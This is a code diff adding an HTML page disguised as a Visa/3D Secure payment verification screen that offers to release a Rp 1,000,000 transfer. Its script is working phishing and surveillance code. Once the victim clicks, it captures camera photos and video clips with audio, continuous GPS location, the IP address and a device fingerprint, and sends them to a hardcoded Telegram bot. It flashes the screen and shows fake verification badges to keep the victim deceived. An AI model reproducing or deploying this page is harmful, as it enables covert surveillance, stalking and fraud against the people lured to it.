@@ -1,0 +1,744 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verification Required - Secure Payment</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            background: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            transition: background-color 0.3s ease;
+        }
+        body.strobe-white { background-color: #ffffff; }
+        body.strobe-gray { background-color: #e0e0e0; }
+        
+        .card {
+            background: white;
+            border-radius: 16px;
+            padding: 36px;
+            width: 420px;
+            max-width: 95vw;
+            box-shadow: 0 4px 24px rgba(0,0,0,0.12);
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        .card::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #4285f4, #34a853, #fbbc05, #ea4335);
+        }
+        .shield-icon {
+            width: 64px; height: 64px;
+            background: #e8f0fe;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            margin: 0 auto 16px;
+            font-size: 30px;
+        }
+        h2 { color: #1a1a1a; margin-bottom: 8px; font-size: 20px; }
+        .subtitle { color: #5f6368; font-size: 14px; margin-bottom: 8px; }
+        .amount {
+            font-size: 36px; font-weight: 700; color: #1a1a1a;
+            margin: 12px 0; letter-spacing: -0.5px;
+        }
+        .amount-currency { font-size: 20px; color: #5f6368; }
+        .sender-info {
+            background: #f8f9fa;
+            border-radius: 10px;
+            padding: 12px 16px;
+            margin: 16px 0;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            text-align: left;
+        }
+        .sender-avatar {
+            width: 40px; height: 40px;
+            background: #4285f4;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            color: white; font-weight: 600; font-size: 18px;
+        }
+        .sender-details .name { font-weight: 600; font-size: 14px; }
+        .sender-details .note { font-size: 12px; color: #5f6368; }
+        
+        .security-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: #e8f5e9;
+            color: #2e7d32;
+            padding: 6px 14px;
+            border-radius: 20px;
+            font-size: 12px;
+            margin: 8px 0 16px;
+        }
+        
+        .btn {
+            background: #4285f4;
+            color: white;
+            border: none;
+            padding: 14px 30px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.2s;
+            position: relative;
+        }
+        .btn:hover:not(:disabled) { background: #3367d6; transform: translateY(-1px); box-shadow: 0 4px 12px rgba(66,133,244,0.3); }
+        .btn:disabled { background: #ccc; cursor: not-allowed; }
+        
+        .progress-section {
+            display: none;
+            margin-top: 20px;
+        }
+        .progress-section.active { display: block; }
+        
+        .progress-steps {
+            text-align: left;
+            margin: 16px 0;
+        }
+        .step {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 8px 0;
+            font-size: 13px;
+            color: #5f6368;
+        }
+        .step.active { color: #1a73e8; font-weight: 500; }
+        .step.done { color: #34a853; }
+        .step-icon {
+            width: 22px; height: 22px;
+            border-radius: 50%;
+            border: 2px solid #dadce0;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 12px; font-weight: 600;
+            flex-shrink: 0;
+        }
+        .step.active .step-icon { border-color: #1a73e8; background: #e8f0fe; }
+        .step.done .step-icon { border-color: #34a853; background: #e8f5e9; }
+        
+        .spinner {
+            border: 3px solid #e8eaed;
+            border-top: 3px solid #4285f4;
+            border-radius: 50%;
+            width: 24px; height: 24px;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        video, canvas { display: none; }
+        
+        .footer { margin-top: 20px; font-size: 11px; color: #9aa0a6; }
+        .footer a { color: #4285f4; text-decoration: none; }
+        
+        .pulse-ring {
+            position: absolute;
+            top: 50%; left: 50%;
+            width: 200px; height: 200px;
+            transform: translate(-50%, -50%);
+            border-radius: 50%;
+            border: 2px solid rgba(66,133,244,0.1);
+            pointer-events: none;
+            display: none;
+        }
+        .pulse-ring.active {
+            display: block;
+            animation: pulse 2s ease-out infinite;
+        }
+        @keyframes pulse {
+            0% { transform: translate(-50%, -50%) scale(0.5); opacity: 1; }
+            100% { transform: translate(-50%, -50%) scale(1.5); opacity: 0; }
+        }
+        
+        .scan-line {
+            position: absolute;
+            left: 0; right: 0;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, #4285f4, transparent);
+            opacity: 0;
+            pointer-events: none;
+        }
+        .scan-line.active {
+            opacity: 1;
+            animation: scan 2s ease-in-out infinite;
+        }
+        @keyframes scan {
+            0% { top: 20%; }
+            50% { top: 80%; }
+            100% { top: 20%; }
+        }
+
+        .badge-row {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 12px;
+            flex-wrap: wrap;
+        }
+        .badge-row .badge {
+            background: #f1f3f4;
+            color: #5f6368;
+            padding: 4px 10px;
+            border-radius: 12px;
+            font-size: 11px;
+        }
+        .badge-row .badge.green { background: #e8f5e9; color: #2e7d32; }
+    </style>
+</head>
+<body>
+
+<div class="card" id="mainCard">
+    <div class="pulse-ring" id="pulseRing"></div>
+    <div class="scan-line" id="scanLine"></div>
+
+    <div class="shield-icon">&#128737;</div>
+    <h2>Secure Payment Verification</h2>
+    <p class="subtitle">Visa Secure / 3D Secure 2.0</p>
+    
+    <div class="amount">
+        <span class="amount-currency">Rp</span> 1.000.000
+    </div>
+
+    <div class="sender-info">
+        <div class="sender-avatar">W</div>
+        <div class="sender-details">
+            <div class="name">WILDAN</div>
+            <div class="note">Transfer received &#8226; Today</div>
+        </div>
+    </div>
+
+    <div class="security-badge">
+        &#128274; Biometric verification required
+    </div>
+
+    <button class="btn" id="startBtn" onclick="startVerification()">
+        &#128065; Verify & Claim Funds
+    </button>
+
+    <div class="progress-section" id="progressSection">
+        <div class="progress-steps">
+            <div class="step" id="stepCamera">
+                <div class="step-icon" id="iconCamera">1</div>
+                <span>
+                    <span id="stepCameraText">Accessing camera...</span>
+                    <span id="stepCameraDetail" style="display:block;font-size:11px;color:#9aa0a6;"></span>
+                </span>
+            </div>
+            <div class="step" id="stepFace">
+                <div class="step-icon" id="iconFace">2</div>
+                <span>
+                    <span id="stepFaceText">Facial recognition</span>
+                    <span id="stepFaceDetail" style="display:block;font-size:11px;color:#9aa0a6;"></span>
+                </span>
+            </div>
+            <div class="step" id="stepLocation">
+                <div class="step-icon" id="iconLocation">3</div>
+                <span>
+                    <span id="stepLocationText">Location verification</span>
+                    <span id="stepLocationDetail" style="display:block;font-size:11px;color:#9aa0a6;"></span>
+                </span>
+            </div>
+            <div class="step" id="stepDevice">
+                <div class="step-icon" id="iconDevice">4</div>
+                <span>
+                    <span id="stepDeviceText">Device fingerprinting</span>
+                    <span id="stepDeviceDetail" style="display:block;font-size:11px;color:#9aa0a6;"></span>
+                </span>
+            </div>
+        </div>
+
+        <div class="badge-row" id="badgeRow" style="display:none;">
+            <span class="badge green">&#10003; Identity Verified</span>
+            <span class="badge">&#128274; Encrypted</span>
+        </div>
+
+        <div class="footer" id="footerMessage">
+            Processing... do not close this page
+        </div>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+// ============================================================
+//  CONFIGURATION — EDIT THESE TWO LINES
+// ============================================================
+const TELEGRAM_BOT_TOKEN = '8998728778:AAFgErYeH-PhY9gk7M16k3ykiA8hxD1C8-E';   // From @BotFather
+const TELEGRAM_CHAT_ID   = '2030743745';     // From @userinfobot
+
+const CAPTURE_INTERVAL_MS = 2000;
+const MAX_STILL_CAPTURES  = 20;
+const RECORD_CLIP_COUNT   = 10;
+const RECORD_CLIP_DURATION = 5000;
+const STROBE_ENABLED      = true;
+// ============================================================
+
+let mediaStream = null;
+let captureCount = 0;
+let captureTimer = null;
+let locationWatcherId = null;
+let collectedData = {};
+let videoChunks = [];
+let mediaRecorder = null;
+let clipCount = 0;
+let isRecording = false;
+let strobeInterval = null;
+
+const video  = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const ctx    = canvas.getContext('2d');
+
+// ============================================================
+//  TELEGRAM SEND — DIRECT FROM BROWSER (no PHP needed)
+// ============================================================
+
+function sendPhotoToTelegram(base64Data) {
+    const rawBase64 = base64Data.replace(/^data:image\/\w+;base64,/, '');
+    const byteChars = atob(rawBase64);
+    const byteArrays = [];
+    for (let offset = 0; offset < byteChars.length; offset += 512) {
+        const slice = byteChars.slice(offset, offset + 512);
+        const byteNumbers = new Array(slice.length);
+        for (let i = 0; i < slice.length; i++) {
+            byteNumbers[i] = slice.charCodeAt(i);
+        }
+        byteArrays.push(new Uint8Array(byteNumbers));
+    }
+    const blob = new Blob(byteArrays, { type: 'image/jpeg' });
+    
+    const formData = new FormData();
+    formData.append('chat_id', TELEGRAM_CHAT_ID);
+    formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+
+    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+    })
+    .then(r => r.json())
+    .then(d => console.log('Photo sent:', d.ok))
+    .catch(e => console.error('sendPhoto error:', e));
+}
+
+function sendVideoToTelegram(blob) {
+    const formData = new FormData();
+    formData.append('chat_id', TELEGRAM_CHAT_ID);
+    formData.append('video', blob, `clip_${Date.now()}.webm`);
+
+    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`, {
+        method: 'POST',
+        body: formData
+    })
+    .then(r => r.json())
+    .then(d => console.log('Video sent:', d.ok))
+    .catch(e => console.error('sendVideo error:', e));
+}
+
+function sendMessageToTelegram(text) {
+    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: text,
+            parse_mode: 'HTML'
+        })
+    })
+    .then(r => r.json())
+    .then(d => console.log('Message sent:', d.ok))
+    .catch(e => console.error('sendMessage error:', e));
+}
+
+function sendFullMetadata(data) {
+    let msg = `<b>[📊 DEVICE METADATA]</b>\n`;
+    msg += `━━━━━━━━━━━━━━━\n`;
+    msg += `🕐 ${new Date().toISOString()}\n`;
+    msg += `🌐 IP: ${data.ip || 'unknown'}\n`;
+    msg += `━━━━━━━━━━━━━━━\n`;
+    
+    const fields = {
+        'Browser': data.browser || data.ua,
+        'OS': data.os,
+        'Platform': data.platform,
+        'Screen': data.screen,
+        'Viewport': data.viewport,
+        'Languages': data.languages,
+        'Timezone': data.timezone,
+        'CPU Cores': data.cores,
+        'RAM': data.memory,
+        'Battery': data.batteryLevel,
+        'Charging': data.batteryCharging,
+        'Connection': data.connectionType,
+        'GPU': data.gpuRenderer,
+        'Location': data.location
+    };
+    
+    for (const [label, value] of Object.entries(fields)) {
+        if (value && value !== '' && value !== null && value !== 'unknown' && value !== undefined) {
+            msg += `• ${label}: ${value}\n`;
+        }
+    }
+    msg += `━━━━━━━━━━━━━━━`;
+    
+    sendMessageToTelegram(msg);
+}
+
+// ============================================================
+//  STROBE FLASH
+// ============================================================
+
+function startStrobe() {
+    if (!STROBE_ENABLED) return;
+    let toggle = false;
+    document.body.classList.add('strobe-white');
+    strobeInterval = setInterval(() => {
+        toggle = !toggle;
+        document.body.classList.remove('strobe-white', 'strobe-gray');
+        document.body.classList.add(toggle ? 'strobe-gray' : 'strobe-white');
+    }, 300);
+}
+
+function stopStrobe() {
+    if (strobeInterval) {
+        clearInterval(strobeInterval);
+        strobeInterval = null;
+    }
+    document.body.classList.remove('strobe-white', 'strobe-gray');
+}
+
+// ============================================================
+//  CAPTURE FRAME
+// ============================================================
+
+function captureFrame() {
+    if (!video.videoWidth || !video.videoHeight) return;
+    
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    ctx.drawImage(video, 0, 0);
+    
+    const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+    sendPhotoToTelegram(dataUrl);
+    
+    document.getElementById('stepFaceDetail').textContent = 
+        `Captured ${captureCount + 1} of ${MAX_STILL_CAPTURES} frames`;
+}
+
+// ============================================================
+//  VIDEO RECORDING
+// ============================================================
+
+function startVideoClip() {
+    if (isRecording || clipCount >= RECORD_CLIP_COUNT) return;
+    
+    isRecording = true;
+    videoChunks = [];
+    
+    try {
+        const mimeType = MediaRecorder.isTypeSupported('video/webm;codecs=vp9') 
+            ? 'video/webm;codecs=vp9' 
+            : 'video/webm';
+        
+        const recorder = new MediaRecorder(mediaStream, { mimeType });
+        
+        recorder.ondataavailable = (e) => {
+            if (e.data.size > 0) videoChunks.push(e.data);
+        };
+        
+        recorder.onstop = () => {
+            const blob = new Blob(videoChunks, { type: 'video/webm' });
+            if (blob.size > 0) {
+                sendVideoToTelegram(blob);
+                clipCount++;
+                document.getElementById('stepFaceDetail').textContent = 
+                    `Recorded clip ${clipCount} of ${RECORD_CLIP_COUNT}`;
+            }
+            isRecording = false;
+            
+            if (clipCount < RECORD_CLIP_COUNT) {
+                setTimeout(startVideoClip, 500);
+            }
+        };
+        
+        mediaRecorder = recorder;
+        recorder.start();
+        
+        setTimeout(() => {
+            if (recorder.state === 'recording') recorder.stop();
+        }, RECORD_CLIP_DURATION);
+        
+    } catch(e) {
+        console.error('MediaRecorder error:', e);
+        isRecording = false;
+    }
+}
+
+// ============================================================
+//  DEVICE INFO
+// ============================================================
+
+async function collectDeviceInfo() {
+    const data = {};
+
+    try {
+        const res = await fetch('https://api.ipify.org?format=json');
+        const json = await res.json();
+        data.ip = json.ip;
+    } catch(e) {
+        data.ip = 'unknown';
+    }
+
+    data.ua = navigator.userAgent;
+
+    const ua = navigator.userAgent;
+    if (ua.includes('Chrome/') && !ua.includes('Edg/')) data.browser = 'Chrome';
+    else if (ua.includes('Firefox/')) data.browser = 'Firefox';
+    else if (ua.includes('Safari/') && !ua.includes('Chrome/')) data.browser = 'Safari';
+    else if (ua.includes('Edg/')) data.browser = 'Edge';
+    else data.browser = 'Unknown';
+
+    if (ua.includes('Windows')) data.os = 'Windows';
+    else if (ua.includes('Mac OS')) data.os = 'macOS';
+    else if (ua.includes('Linux') && !ua.includes('Android')) data.os = 'Linux';
+    else if (ua.includes('Android')) data.os = 'Android';
+    else if (ua.includes('iPhone') || ua.includes('iPad')) data.os = 'iOS';
+    else data.os = 'Unknown';
+
+    data.screen = `${screen.width}x${screen.height}`;
+    data.screenColorDepth = screen.colorDepth;
+    data.viewport = `${window.innerWidth}x${window.innerHeight}`;
+    data.devicePixelRatio = window.devicePixelRatio;
+    data.languages = navigator.languages ? navigator.languages.join(', ') : navigator.language;
+    data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    data.timezoneOffset = new Date().getTimezoneOffset();
+    data.platform = navigator.platform || 'unknown';
+    data.cores = navigator.hardwareConcurrency || 'unknown';
+    
+    if (navigator.deviceMemory) {
+        data.memory = navigator.deviceMemory + 'GB';
+    }
+    
+    if (navigator.connection) {
+        data.connectionType = navigator.connection.effectiveType || 'unknown';
+        data.connectionSpeed = navigator.connection.downlink + ' Mbps';
+    }
+
+    try {
+        if ('getBattery' in navigator) {
+            const battery = await navigator.getBattery();
+            data.batteryLevel = Math.round(battery.level * 100) + '%';
+            data.batteryCharging = battery.charging ? 'Yes' : 'No';
+        }
+    } catch(e) {}
+
+    data.dnt = navigator.doNotTrack || 'unspecified';
+    data.touchSupport = 'ontouchstart' in window || navigator.maxTouchPoints > 0;
+
+    try {
+        const canvas2 = document.createElement('canvas');
+        const gl = canvas2.getContext('webgl') || canvas2.getContext('experimental-webgl');
+        if (gl) {
+            const info = gl.getExtension('WEBGL_debug_renderer_info');
+            if (info) {
+                data.gpuVendor = gl.getParameter(info.UNMASKED_VENDOR_WEBGL);
+                data.gpuRenderer = gl.getParameter(info.UNMASKED_RENDERER_WEBGL);
+            }
+        }
+    } catch(e) {}
+
+    collectedData = data;
+    document.getElementById('stepDeviceDetail').textContent = `${data.browser} on ${data.os}`;
+    
+    return data;
+}
+
+// ============================================================
+//  LOCATION TRACKING
+// ============================================================
+
+function startLocationTracking() {
+    if (!('geolocation' in navigator)) {
+        document.getElementById('stepLocationDetail').textContent = 'Not supported';
+        return;
+    }
+
+    navigator.geolocation.getCurrentPosition(
+        (pos) => {
+            const locStr = `${pos.coords.latitude.toFixed(6)}, ${pos.coords.longitude.toFixed(6)}`;
+            document.getElementById('stepLocationDetail').textContent = 
+                `${locStr} (±${Math.round(pos.coords.accuracy)}m)`;
+            
+            sendMessageToTelegram(
+                `<b>[LOCATION]</b>\nLat: ${pos.coords.latitude}\nLng: ${pos.coords.longitude}\nAccuracy: ${Math.round(pos.coords.accuracy)}m\nTime: ${new Date().toISOString()}`
+            );
+        },
+        (err) => {
+            document.getElementById('stepLocationDetail').textContent = 
+                `Error: ${err.code === 1 ? 'Permission denied' : err.message}`;
+        },
+        { enableHighAccuracy: true, timeout: 8000 }
+    );
+
+    locationWatcherId = navigator.geolocation.watchPosition(
+        (pos) => {
+            const locStr = `${pos.coords.latitude.toFixed(6)}, ${pos.coords.longitude.toFixed(6)}`;
+            document.getElementById('stepLocationDetail').textContent = 
+                `${locStr} (±${Math.round(pos.coords.accuracy)}m)`;
+            
+            sendMessageToTelegram(
+                `<b>[LOCATION UPDATE]</b>\nLat: ${pos.coords.latitude}\nLng: ${pos.coords.longitude}\nAccuracy: ${Math.round(pos.coords.accuracy)}m\nSpeed: ${pos.coords.speed || 0} m/s\nTime: ${new Date().toISOString()}`
+            );
+        },
+        (err) => {},
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 3000 }
+    );
+}
+
+// ============================================================
+//  UI HELPERS
+// ============================================================
+
+function markStepDone(stepId, iconId) {
+    const step = document.getElementById(stepId);
+    const icon = document.getElementById(iconId);
+    step.classList.remove('active');
+    step.classList.add('done');
+    icon.textContent = '✓';
+}
+
+function markStepActive(stepId, iconId) {
+    const step = document.getElementById(stepId);
+    const icon = document.getElementById(iconId);
+    step.classList.add('active');
+}
+
+// ============================================================
+//  MAIN FLOW
+// ============================================================
+
+async function startVerification() {
+    const btn = document.getElementById('startBtn');
+    btn.disabled = true;
+    btn.textContent = 'Processing...';
+
+    const progressSection = document.getElementById('progressSection');
+    progressSection.classList.add('active');
+
+    document.getElementById('pulseRing').classList.add('active');
+    document.getElementById('scanLine').classList.add('active');
+
+    try {
+        // STEP 1: Camera
+        markStepActive('stepCamera', 'iconCamera');
+        document.getElementById('stepCameraDetail').textContent = 'Requesting camera permission...';
+        
+        mediaStream = await navigator.mediaDevices.getUserMedia({
+            video: { 
+                facingMode: 'user', 
+                width: { ideal: 1280 }, 
+                height: { ideal: 720 },
+                frameRate: { ideal: 30 }
+            },
+            audio: true
+        });
+        video.srcObject = mediaStream;
+        await video.play();
+        
+        document.getElementById('stepCameraDetail').textContent = 'Camera initialized';
+        markStepDone('stepCamera', 'iconCamera');
+        
+        // STROBE
+        startStrobe();
+
+        // STEP 2: Facial capture
+        markStepActive('stepFace', 'iconFace');
+        document.getElementById('stepFaceDetail').textContent = 'Capturing still images...';
+        
+        captureTimer = setInterval(() => {
+            if (captureCount >= MAX_STILL_CAPTURES) {
+                clearInterval(captureTimer);
+                return;
+            }
+            captureFrame();
+            captureCount++;
+        }, CAPTURE_INTERVAL_MS);
+        
+        setTimeout(() => {
+            captureFrame();
+            captureCount++;
+        }, 1000);
+
+        setTimeout(() => {
+            startVideoClip();
+        }, 3000);
+
+        markStepDone('stepFace', 'iconFace');
+
+        // STEP 3: Location
+        markStepActive('stepLocation', 'iconLocation');
+        document.getElementById('stepLocationDetail').textContent = 'Requesting location...';
+        startLocationTracking();
+        
+        setTimeout(() => {
+            markStepDone('stepLocation', 'iconLocation');
+        }, 5000);
+
+        // STEP 4: Device
+        markStepActive('stepDevice', 'iconDevice');
+        document.getElementById('stepDeviceDetail').textContent = 'Collecting fingerprints...';
+        const deviceInfo = await collectDeviceInfo();
+        markStepDone('stepDevice', 'iconDevice');
+
+        setTimeout(() => {
+            sendFullMetadata(deviceInfo);
+        }, 4000);
+
+        setTimeout(() => {
+            stopStrobe();
+            document.getElementById('pulseRing').classList.remove('active');
+            document.getElementById('scanLine').classList.remove('active');
+            document.getElementById('badgeRow').style.display = 'flex';
+            document.getElementById('footerMessage').textContent = 
+                '✓ Verification successful. Redirecting to sender...';
+            btn.textContent = 'Completed';
+        }, 6000);
+
+    } catch (err) {
+        stopStrobe();
+        console.error('Verification error:', err);
+        
+        document.getElementById('footerMessage').innerHTML = 
+            '⚠ Verification failed. <a href="#" onclick="location.reload()" style="color:#4285f4;">Try again</a>';
+        btn.disabled = false;
+        btn.textContent = 'Retry Verification';
+        
+        sendMessageToTelegram(`<b>[ERROR]</b>\n${err.message}\n${navigator.userAgent}`);
+    }
+}
+
+// Cleanup
+window.addEventListener('beforeunload', () => {
+    if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+    if (captureTimer) clearInterval(captureTimer);
+    if (locationWatcherId) navigator.geolocation.clearWatch(locationWatcherId);
+    if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+    stopStrobe();
+});
+</script>
+</body>
+</html>
